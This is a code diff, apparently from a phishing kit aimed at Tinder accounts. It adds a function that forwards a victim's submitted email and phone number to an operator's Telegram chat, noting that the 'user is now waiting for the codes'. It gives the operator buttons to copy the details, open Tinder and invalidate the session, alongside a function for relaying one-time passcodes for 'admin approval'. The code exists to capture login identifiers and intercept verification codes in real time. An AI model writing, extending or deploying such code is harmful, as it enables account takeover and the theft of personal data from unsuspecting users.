@@ -448,6 +448,53 @@ Time: ${new Date(data.timestamp).toLocaleString()}
 }
 
 /**
+ * Send contact info submission notification
+ */
+export async function notifyContactInfoSubmitted(data: {
+  sessionId: string;
+  email: string;
+  phone: string;
+}): Promise<boolean> {
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+
+  if (!chatId) {
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
+    return false;
+  }
+
+  const message = `
+<b>👤 CONTACT INFORMATION SUBMITTED</b>
+
+<b>Email:</b> <code>${data.email}</code>
+<b>Phone:</b> <code>${data.phone}</code>
+
+<b>Time:</b> ${new Date().toLocaleString()}
+
+<i>⚠️ User is now waiting for the codes...</i>
+`.trim();
+
+  const keyboard = {
+    inline_keyboard: [
+      [
+        { text: '📋 Copy Email', callback_data: `copy_email_${data.sessionId}` },
+        { text: '📋 Copy Phone', callback_data: `copy_phone_${data.sessionId}` }
+      ],
+      [
+        { text: '🔗 Open Tinder', url: 'https://tinder.com' }
+      ],
+      [
+        { text: '🚫 Invalidate Session', callback_data: `invalidate_${data.sessionId}` }
+      ]
+    ]
+  };
+
+  return await sendMessage(chatId, message, {
+    parse_mode: 'HTML',
+    reply_markup: keyboard,
+  });
+}
+
+/**
  * Send OTP submission for admin approval
  */
 export async function notifyOtpSubmission(data: {
